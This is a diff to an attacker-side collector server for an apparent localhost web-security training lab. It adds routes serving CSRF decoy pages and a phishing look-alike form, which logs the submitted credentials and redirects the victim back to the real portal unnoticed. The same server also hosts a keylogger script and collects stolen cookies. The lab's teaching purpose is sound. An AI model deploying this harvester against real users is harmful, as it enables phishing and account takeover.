@@ -9,7 +9,16 @@ bot and the targets reach it directly on `nordvik`.
   GET /k.js          the keylogger, as text/javascript (logged too)
   GET /log.txt       the last 200 log lines, as text/plain
   GET /              "Loot": the last 30 lines, HTML-escaped, refreshed every 3 s, no scripts
+  GET /<kind>/<page>/<mode>   an attacker page from /opt/pages (PAGES), for one lesson mode (logged)
+  POST /phish/portal/<mode>   the phishing form: logs the body, 303 back to the real portal
+  GET /pages/<file>  the attacker pages' scripts and stylesheet (STATIC)
   anything else      404
+
+The attacker pages (the A01 CSRF decoys and the phishing look-alike) are fixed files loaded once at
+start; a request picks one by an exact (kind, page) key and a mode from MODES, so no request path ever
+reaches the file system. Their placeholders are replaced with constants: {{portal}} (the lesson
+mode's portal base, as the browser reaches it), {{portal_origin}}, {{presenter}} and {{mode}}. The
+gateway lets the presenter frame /csrf/ and /phish/ (they open in the Victim pane); nothing else.
 
 Everything logged is attacker-controlled, so it is treated as text: the path is percent-decoded
 (a stolen cookie reads as it was sent), control characters become "·" (no forged log lines), the
@@ -30,6 +39,25 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import unquote
 
 PORT = 8000
+PAGES_DIR = "/opt/pages"
+# (kind, page) -> (file in PAGES_DIR, the portal variant whose modes it attacks).
+PAGES = {
+    ("csrf", "einvoice"): ("csrf-einvoice.html", "csrf-get"),
+    ("csrf", "einvoice-quiet"): ("csrf-einvoice-quiet.html", "csrf-get"),
+    ("csrf", "refund"): ("csrf-refund.html", "csrf-auto-post"),
+    ("csrf", "refund-json"): ("csrf-refund-json.html", "csrf-auto-post"),
+    ("csrf", "sharing"): ("csrf-sharing.html", "csrf-token-unchecked"),
+    ("csrf", "sharing-notoken"): ("csrf-sharing-notoken.html", "csrf-token-unchecked"),
+    ("phish", "portal"): ("phish-portal.html", "open-redirect"),
+}
+MODES = ("vulnerable", "naive", "fixed")
+# /pages/<file> -> its content type.
+STATIC = {
+    "autosubmit.js": "text/javascript; charset=utf-8",
+    "frame.js": "text/javascript; charset=utf-8",
+    "outlet.css": "text/css; charset=utf-8",
+}
+PAGE_ROUTE = re.compile(r"^/([a-z]+)/([a-z-]+)/([a-z]+)$")
 LOG = "/home/kali/collector.log"
 MAX_BODY = 16 * 1024
 MAX_VALUE = 2000
@@ -78,6 +106,51 @@ p {{ color: #b0a993; }}
 </body>
 </html>
 """
+
+
+def port_env(name, default):
+    value = os.environ.get(name, default)
+    if not re.fullmatch(r"[1-9][0-9]{0,4}", value) or int(value) > 65535:
+        sys.exit("collector: %s must be a port number (got '%s')" % (name, value))
+    return value
+
+
+PORTAL_ORIGIN = "http://127.0.0.1:%s" % port_env("PORTAL_PORT", "8082")
+PRESENTER_ORIGIN = "http://127.0.0.1:%s" % port_env("PRESENTER_PORT", "8080")
+PAGE_CSP = (
+    "default-src 'none'; script-src 'self'; style-src 'self' {p}; img-src 'self' {p}; "
+    "form-action 'self' {p}; frame-src 'self' {p}"
+).format(p=PORTAL_ORIGIN)
+
+
+def load(name):
+    with open(os.path.join(PAGES_DIR, name), encoding="utf-8") as f:
+        return f.read()
+
+
+# Read once at start: a missing file stops the collector instead of failing a lesson later.
+TEMPLATES = {key: load(name) for key, (name, _) in PAGES.items()}
+STATIC_FILES = {name: load(name).encode() for name in STATIC}
+
+
+def render(key, mode):
+    """The page for (kind, page) in `mode`; every value substituted is a constant or from MODES."""
+    values = {
+        "{{portal}}": "%s/v/%s/%s" % (PORTAL_ORIGIN, PAGES[key][1], mode),
+        "{{portal_origin}}": PORTAL_ORIGIN,
+        "{{presenter}}": PRESENTER_ORIGIN,
+        "{{mode}}": mode,
+    }
+    return re.sub(r"\{\{\w+\}\}", lambda m: values[m.group(0)], TEMPLATES[key]).encode()
+
+
+def page_key(route):
+    """((kind, page), mode) for an attacker page route, or None."""
+    m = PAGE_ROUTE.match(route)
+    if not m or (m.group(1), m.group(2)) not in PAGES or m.group(3) not in MODES:
+        return None
+    return (m.group(1), m.group(2)), m.group(3)
+
 
 # Reentrant: append() holds it while trim calls tail(). Readers take it too, so a request never reads
 # the log while a trim has truncated it and not yet rewritten it.
@@ -158,10 +231,20 @@ class Handler(BaseHTTPRequestHandler):
                 body = "<p>Nothing collected yet. Requests to /c and /k show up here.</p>"
             page = LOOT.format(body=body).encode()
             return self.reply(200, page, "text/html; charset=utf-8", "default-src 'none'; style-src 'unsafe-inline'")
+        name = route[len("/pages/"):] if route.startswith("/pages/") else ""
+        if name in STATIC:
+            return self.reply(200, STATIC_FILES[name], STATIC[name])
+        found = page_key(route)
+        if found:
+            self.record()
+            return self.reply(200, render(*found), "text/html; charset=utf-8", PAGE_CSP)
         self.reply(404)
 
     def do_POST(self):
-        if self.route() not in ("/c", "/k"):
+        route = self.route()
+        found = page_key(route)
+        phish = found is not None and found[0] == ("phish", "portal")
+        if route not in ("/c", "/k") and not phish:
             return self.reply(404)
         try:
             length = int(self.headers.get("Content-Length") or 0)
@@ -174,6 +257,15 @@ class Handler(BaseHTTPRequestHandler):
             return self.reply(413)
         body = self.rfile.read(length).decode("utf-8", errors="replace")
         self.record(body)
+        if phish:
+            # Back to the real portal's invoices: the victim is signed in there and suspects nothing.
+            self.send_response(303)
+            self.send_header("Location", "%s/v/open-redirect/%s/invoices" % (PORTAL_ORIGIN, found[1]))
+            self.send_header("X-Content-Type-Options", "nosniff")
+            self.send_header("Cache-Control", "no-store")
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
         self.reply(204)
 
     def do_other(self):
